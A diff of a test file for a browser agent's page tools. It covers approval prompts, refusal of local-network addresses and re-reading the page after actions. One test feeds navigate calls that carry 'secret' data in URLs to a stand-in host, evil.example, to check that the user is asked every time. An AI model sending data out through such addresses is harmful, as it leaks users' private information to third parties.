@@ -82,7 +82,14 @@ describe('page tools', () => {
     loading: false,
   });
   function setup() {
-    const state = { active: 1, open: [1, 2], loadingFor: 0, url: 'https://shop.example/' };
+    const state = {
+      active: 1,
+      open: [1, 2],
+      loadingFor: 0,
+      url: 'https://shop.example/',
+      /** What each reading returns; the last one repeats. */
+      readings: [snapshot(NODES, { title: 'A\nB' })],
+    };
     const send = vi.fn((_id: number, request: RulexRequest) => {
       if (state.loadingFor-- > 0) {
         return Promise.reject(
@@ -92,7 +99,9 @@ describe('page tools', () => {
       const data =
         request.type === 'content/ping'
           ? { service: 'content', ready: true }
-          : snapshot(NODES, { title: 'A\nB' });
+          : state.readings.length > 1
+            ? state.readings.shift()
+            : state.readings[0];
       return Promise.resolve({ ok: true, data });
     });
     const shots: CaptureResult[] = [];
@@ -146,7 +155,19 @@ describe('page tools', () => {
       capture,
       act,
     });
-    const openPage = (continued = false) => open({ ask, signal: abort.signal, continued });
+    const openPage = async (continued = false) => {
+      const page = await open({ ask, signal: abort.signal, continued });
+      return {
+        ...page,
+        /** Lets the time pass that RULEX waits for late changes. */
+        act: async (tool: string, input: unknown) => {
+          const result = page.run(tool, input);
+          result.catch(() => undefined);
+          await vi.runAllTimersAsync();
+          return result;
+        },
+      };
+    };
     return { state, send, shots, capture, openPage, outcomes, act, ask, abort };
   }
 
@@ -155,7 +176,7 @@ describe('page tools', () => {
     const page = await openPage();
     state.active = 2;
     const output = await page.run('read_page', {});
-    expect(output.at(-1)).toEqual({
+    expect(output.output.at(-1)).toEqual({
       type: 'browser_state',
       tabs: [{ tab_id: '1', title: 'A B', url: 'https://shop.example/', active: true }],
     });
@@ -173,7 +194,7 @@ describe('page tools', () => {
     state.loadingFor = 2;
     const reading = page.run('get_page_text', {});
     await vi.runAllTimersAsync();
-    expect((await reading)[0]).toEqual({
+    expect((await reading).output[0]).toEqual({
       type: 'text',
       text: expect.stringContaining('Lamps') as string,
     });
@@ -181,7 +202,7 @@ describe('page tools', () => {
     shots.push({ ok: false, reason: 'loading', message: 'Loading' });
     const shot = page.run('screenshot', {});
     await vi.runAllTimersAsync();
-    expect((await shot)[0]).toEqual({
+    expect((await shot).output[0]).toEqual({
       type: 'image',
       source: { type: 'base64', media_type: 'image/webp', data: 'AAAA' },
     });
@@ -192,12 +213,12 @@ describe('page tools', () => {
   it('asks once per site, and every time before a step with consequences', async () => {
     const { outcomes, act, ask, openPage } = setup();
     const page = await openPage();
-    await page.run('left_click', BUY);
+    await page.act('left_click', BUY);
     expect(ask).toHaveBeenCalledTimes(1);
     expect(ask.mock.calls[0]?.[0].title).toContain('shop.example');
 
     outcomes.push({ status: 'needs_approval', target: 'button "Buy"' });
-    await page.run('left_click', BUY);
+    await page.act('left_click', BUY);
     expect(ask).toHaveBeenCalledTimes(2);
     expect(ask.mock.calls[1]?.[0].detail).toContain('click button "Buy" on shop.example');
     expect(act.mock.calls.map(([request]) => request.approved)).toEqual([
@@ -211,53 +232,53 @@ describe('page tools', () => {
       { status: 'needs_approval', target: 'button "Buy"' },
       { status: 'needs_approval', target: 'button "Buy 100"' },
     );
-    await page.run('left_click', BUY);
+    await page.act('left_click', BUY);
     expect(ask).toHaveBeenCalledTimes(4);
 
-    await page.run('navigate', { url: 'other.example/a' });
+    await page.act('navigate', { url: 'other.example/a' });
     expect(ask.mock.calls[4]?.[0].title).toContain('other.example');
   });
 
   it('shows addresses that could carry data to another site, every time', async () => {
     const { state, ask, openPage } = setup();
     const page = await openPage();
-    await page.run('navigate', { url: 'evil.example' });
+    await page.act('navigate', { url: 'evil.example' });
     expect(ask).toHaveBeenCalledTimes(1);
     for (const path of ['?mail=secret', '#secret', 'secret', `secret/${'x'.repeat(400)}`]) {
       ask.mockClear();
-      await page.run('navigate', { url: `evil.example/${path}` });
+      await page.act('navigate', { url: `evil.example/${path}` });
       expect(ask).toHaveBeenCalledTimes(1);
       expect(ask.mock.calls[0]?.[0].detail).toContain('secret');
     }
     expect(ask.mock.calls[0]?.[0].detail).toContain('characters in total');
     // Within the site the user is on, addresses with parameters are normal.
     ask.mockClear();
-    await page.run('left_click', BUY);
-    await page.run('navigate', { url: 'shop.example/?page=2' });
+    await page.act('left_click', BUY);
+    await page.act('navigate', { url: 'shop.example/?page=2' });
     expect(ask).toHaveBeenCalledTimes(1);
 
     // Not after reading another site, even when the tab is already on the receiving one.
     await page.run('read_page', {});
     state.url = 'https://evil.example/';
     ask.mockClear();
-    await page.run('navigate', { url: 'evil.example/other-secret' });
+    await page.act('navigate', { url: 'evil.example/other-secret' });
     expect(ask).toHaveBeenCalledTimes(1);
     // Allowed sites don't cover addresses that do something by themselves.
     ask.mockClear();
-    await page.run('navigate', { url: 'evil.example/account/delete' });
-    await page.run('navigate', { url: 'evil.example/account/delete' });
+    await page.act('navigate', { url: 'evil.example/account/delete' });
+    await page.act('navigate', { url: 'evil.example/account/delete' });
     expect(ask).toHaveBeenCalledTimes(2);
     ask.mockClear();
     // The very same address was agreed to.
-    await page.run('navigate', { url: 'evil.example/other-secret' });
+    await page.act('navigate', { url: 'evil.example/other-secret' });
     expect(ask).not.toHaveBeenCalled();
   });
 
   it('remembers that earlier messages may hold something from another site', async () => {
     const { ask, openPage } = setup();
     const page = await openPage(true);
-    await page.run('left_click', BUY);
-    await page.run('navigate', { url: 'shop.example/secret' });
+    await page.act('left_click', BUY);
+    await page.act('navigate', { url: 'shop.example/secret' });
     expect(ask).toHaveBeenCalledTimes(2);
   });
 
@@ -268,10 +289,10 @@ describe('page tools', () => {
     for (const name of ['read_page', 'get_page_text', 'screenshot']) {
       await expect(page.run(name, {})).rejects.toThrow('local network');
     }
-    await expect(page.run('left_click', BUY)).rejects.toThrow('local network');
+    await expect(page.act('left_click', BUY)).rejects.toThrow('local network');
     expect(capture).not.toHaveBeenCalled();
     expect(ask).not.toHaveBeenCalled();
-    await page.run('navigate', { url: 'shop.example' });
+    await page.act('navigate', { url: 'shop.example' });
 
     const own = await openPage();
     await expect(own.run('screenshot', {})).resolves.toBeDefined();
@@ -281,16 +302,16 @@ describe('page tools', () => {
     const { outcomes, act, ask, abort, openPage } = setup();
     const page = await openPage();
     ask.mockResolvedValueOnce(false);
-    await expect(page.run('left_click', BUY)).rejects.toThrow('said no');
+    await expect(page.act('left_click', BUY)).rejects.toThrow('said no');
     expect(act).not.toHaveBeenCalled();
 
     outcomes.push({ status: 'needs_approval', target: 'button "Buy"' });
     ask.mockResolvedValueOnce(true).mockResolvedValueOnce(false);
-    await expect(page.run('left_click', BUY)).rejects.toThrow('said no');
+    await expect(page.act('left_click', BUY)).rejects.toThrow('said no');
     expect(act).toHaveBeenCalledTimes(1);
 
     abort.abort();
-    await expect(page.run('left_click', BUY)).rejects.toThrow();
+    await expect(page.act('left_click', BUY)).rejects.toThrow();
     expect(act).toHaveBeenCalledTimes(1);
   });
 
@@ -298,10 +319,10 @@ describe('page tools', () => {
     const { state, act, ask, openPage } = setup();
     state.url = 'chrome://newtab/';
     const page = await openPage();
-    await expect(page.run('navigate', { url: 'http://192.168.1.1/' })).rejects.toThrow('refused');
-    await expect(page.run('left_click', BUY)).rejects.toThrow('regular websites');
+    await expect(page.act('navigate', { url: 'http://192.168.1.1/' })).rejects.toThrow('refused');
+    await expect(page.act('left_click', BUY)).rejects.toThrow('regular websites');
     expect(ask).not.toHaveBeenCalled();
-    await page.run('navigate', { url: 'shop.example' });
+    await page.act('navigate', { url: 'shop.example' });
     expect(act).toHaveBeenCalledWith(expect.objectContaining({ tabId: 1, host: null }));
   });
 
@@ -309,17 +330,17 @@ describe('page tools', () => {
     const { act, openPage } = setup();
     const page = await openPage();
     const at = (x: number) => ({ target: { type: 'coordinate', x, y: 1 } });
-    await expect(page.run('left_click', at(1))).rejects.toThrow('Take a screenshot first');
+    await expect(page.act('left_click', at(1))).rejects.toThrow('Take a screenshot first');
     await page.run('screenshot', {});
-    await expect(page.run('left_click', at(5))).rejects.toThrow('outside the screenshot');
-    await page.run('left_click', at(1));
+    await expect(page.act('left_click', at(5))).rejects.toThrow('outside the screenshot');
+    await page.act('left_click', at(1));
     expect(act.mock.calls[0]?.[0].action).toEqual({
       kind: 'click',
       count: 1,
       target: { x: 1, y: 1 },
     });
-    await page.run('navigate', { url: 'shop.example/b' });
-    await expect(page.run('left_click', at(1))).rejects.toThrow('Take a screenshot first');
+    await page.act('navigate', { url: 'shop.example/b' });
+    await expect(page.act('left_click', at(1))).rejects.toThrow('Take a screenshot first');
   });
 
   it('waits, but not after a stop', async () => {
@@ -327,7 +348,7 @@ describe('page tools', () => {
     const page = await openPage();
     const waiting = page.run('wait', { duration: 2 });
     await vi.advanceTimersByTimeAsync(2000);
-    expect(await waiting).toEqual([{ type: 'text', text: 'Waited 2 seconds.' }]);
+    expect((await waiting).output).toEqual([{ type: 'text', text: 'Waited 2 seconds.' }]);
     const stopped = page.run('wait', { duration: 30 });
     abort.abort();
     await expect(stopped).rejects.toThrow('Stopped');
@@ -337,7 +358,64 @@ describe('page tools', () => {
   it('refuses what RULEX does not have', async () => {
     const page = await setup().openPage();
     await expect(page.run('javascript_exec', {})).rejects.toThrow('not available');
-    await expect(page.run('left_click', {})).rejects.toThrow('target is missing');
+    await expect(page.act('left_click', {})).rejects.toThrow('target is missing');
     await expect(page.run('read_page', { ref: 'e1' })).rejects.toThrow('not supported');
+  });
+
+  it('looks at the page after an action instead of trusting it', async () => {
+    const { state, outcomes, openPage } = setup();
+    const page = await openPage();
+    const said = async (tool: string, input: object) => {
+      const { output, effect, label } = await page.act(tool, input);
+      return { text: String(output[0]?.text), effect, label };
+    };
+    const nothing = await said('left_click', BUY);
+    expect(nothing).toMatchObject({ effect: 'none', label: 'Clicked.' });
+    expect(nothing.text).toContain('Nothing changed');
+
+    // The page reacts late.
+    const more: PageNode = { kind: 'text', text: 'In your basket', inViewport: true };
+    const same = snapshot(NODES);
+    state.readings = [same, same, snapshot([...NODES, more])];
+    const late = await said('left_click', BUY);
+    expect(late.effect).toBe('changed');
+    expect(late.text).toContain('+ text "In your basket"');
+
+    state.readings = [same, snapshot([more], { url: 'https://shop.example/basket' })];
+    const left = await said('left_click', BUY);
+    expect(left.effect).toBe('left');
+    expect(left.text).toContain('This page is open now:\ntext "In your basket"');
+
+    outcomes.push({
+      status: 'done',
+      message: 'Filled in field.',
+      detail: 'It contains "secret".',
+      url: '',
+      title: '',
+    });
+    const filled = await said('form_input', { ...BUY, value: 'secret' });
+    expect(filled).toMatchObject({ effect: 'changed', label: 'Filled in field.' });
+    expect(filled.text).toContain('It contains "secret"');
+    expect((await said('key', { text: 's e c' })).label).toBe('Pressed keys.');
+  });
+
+  it('says so when the page can’t be read after an action', async () => {
+    const { act, state, openPage } = setup();
+    const page = await openPage();
+    act.mockImplementationOnce(() => {
+      state.open = [];
+      return Promise.resolve({
+        ok: true,
+        data: { status: 'done', message: 'Clicked.', url: '', title: '' },
+      });
+    });
+    const { effect, output } = await page.act('left_click', BUY);
+    expect(effect).toBe('unknown');
+    expect(output[0]?.text).toContain('couldn’t read the page afterwards');
+  });
+
+  it('gives a picture for the model and for the user', async () => {
+    const page = await setup().openPage();
+    expect(await page.look()).toMatchObject({ image: { type: 'image' }, shot: { id: 's' } });
   });
 });
